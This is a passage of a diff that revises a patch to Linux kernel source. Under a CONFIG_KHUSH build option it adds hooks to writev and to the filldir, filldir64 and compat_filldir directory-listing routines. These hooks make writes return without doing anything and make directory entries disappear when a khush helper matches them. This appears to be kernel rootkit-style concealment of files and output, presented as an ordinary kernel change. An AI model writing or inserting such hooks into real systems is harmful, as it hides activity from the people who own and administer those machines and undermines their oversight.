@@ -214,7 +214,7 @@ index b4204f0..d93c3b2 100644
  			 unsigned long vlen, rwf_t flags)
  {
 +#ifdef CONFIG_KHUSH
-+	long khush_ret = khush_writev_should_suppress(vec, vlen);
++	long khush_ret = khush_writev_should_suppress(fd, vec, vlen);
 +	if (khush_ret > 0)
 +		return khush_ret;
 +#endif
@@ -249,6 +249,28 @@ index 6d29cab..d08aa48 100644
  		fsnotify_access(file);
  		file_accessed(file);
 @@ -271,6 +279,10 @@ static bool filldir(struct dir_context *ctx, const char *name, int namlen,
+ 	buf->error = verify_dirent_name(name, namlen);
+ 	if (unlikely(buf->error))
+ 		return false;
++#ifdef CONFIG_KHUSH
++	if (khush_vfs_should_hide_dirent(ino, name, namlen))
++		return true;
++#endif
+ 	buf->error = -EINVAL;	/* only used if we fail.. */
+ 	if (reclen > buf->count)
+ 		return false;
+@@ -358,6 +370,10 @@ static bool filldir64(struct dir_context *ctx, const char *name, int namlen,
+ 	buf->error = verify_dirent_name(name, namlen);
+ 	if (unlikely(buf->error))
+ 		return false;
++#ifdef CONFIG_KHUSH
++	if (khush_vfs_should_hide_dirent(ino, name, namlen))
++		return true;
++#endif
+ 	buf->error = -EINVAL;	/* only used if we fail.. */
+ 	if (reclen > buf->count)
+ 		return false;
+@@ -523,6 +539,10 @@ static bool compat_filldir(struct dir_context *ctx, const char *name, int namlen
  	buf->error = verify_dirent_name(name, namlen);
  	if (unlikely(buf->error))
  		return false;
